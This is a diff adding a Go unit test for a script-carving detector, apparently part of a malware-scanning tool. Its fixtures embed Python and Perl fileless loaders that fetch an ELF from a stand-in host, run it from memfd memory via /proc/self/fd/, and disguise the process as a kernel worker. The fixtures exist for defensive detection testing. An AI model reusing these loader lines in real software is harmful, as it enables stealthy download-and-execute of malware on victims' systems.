@@ -218,6 +218,63 @@ func TestCarveScripts_XORLoaderAndNoPEImportFP(t *testing.T) {
 	}
 }
 
+func TestCarveScripts_LinuxMemfdFilelessLoaderAndNoSymbolFP(t *testing.T) {
+	blob := make([]byte, 48*1024)
+
+	// 1. Positive: Python in-memory memfd_create + /proc/self/fd/ fileless loader.
+	pyLoader := strings.Join([]string{
+		"import ctypes, os, urllib.request",
+		"data = urllib.request.urlopen('http://198.51.100.55/stage.elf').read()",
+		"fd = os.memfd_create('kworker', 0)",
+		"os.write(fd, data)",
+		"os.execve(f'/proc/self/fd/{fd}', ['[kworker/0:1]'], os.environ)",
+	}, "\n")
+	copy(blob[2048:], pyLoader)
+
+	// 2. Positive: Perl syscall(319) + /proc/self/fd/ fileless loader.
+	perlLoader := strings.Join([]string{
+		"#!/usr/bin/perl",
+		"$fd = syscall(319, '', 1);",
+		"open($fh, '>&=' . $fd);",
+		"print $fh $payload;",
+		"exec {'/proc/self/fd/' . $fd} '[kworker/u2:0]';",
+	}, "\n")
+	copy(blob[16384:], perlLoader)
+
+	// 3. Negative: bare glibc symbol table entries must NOT false-positive.
+	copy(blob[28672:], "libc.so.6\x00memfd_create\x00__GI_memfd_create\x00fexecve\x00")
+	// 4. Negative: plain text mentioning memfd_create without script/loader context.
+	copy(blob[32768:], "glibc manual page for memfd_create anonymous memory file descriptor")
+	// 5. Negative: ordinary log message referencing /proc/self/fd/ without loader context.
+	copy(blob[36864:], "warning: unable to inspect /proc/self/fd/3 permission denied")
+
+	scripts := CarveScripts(blob, 0)
+	if len(scripts) != 2 {
+		t.Fatalf("got %d carved scripts, want 2: %+v", len(scripts), scripts)
+	}
+
+	var sawPy, sawPerl bool
+	for _, sc := range scripts {
+		indSet := strings.Join(sc.Indicators, ",")
+		switch sc.Language {
+		case "python":
+			if strings.Contains(indSet, "memfd_create") &&
+				strings.Contains(indSet, "proc_self_fd") &&
+				len(sc.URLs) == 1 && sc.URLs[0] == "http://198.51.100.55/stage.elf" {
+				sawPy = true
+			}
+		case "perl":
+			if strings.Contains(indSet, "syscall_319") &&
+				strings.Contains(indSet, "proc_self_fd") {
+				sawPerl = true
+			}
+		}
+	}
+	if !sawPy || !sawPerl {
+		t.Fatalf("expected Python and Perl Linux fileless loaders, got py=%v perl=%v (%+v)", sawPy, sawPerl, scripts)
+	}
+}
+
 func TestCarveCredentials_DockerAndStealer(t *testing.T) {
 	blob := make([]byte, 16*1024)
 
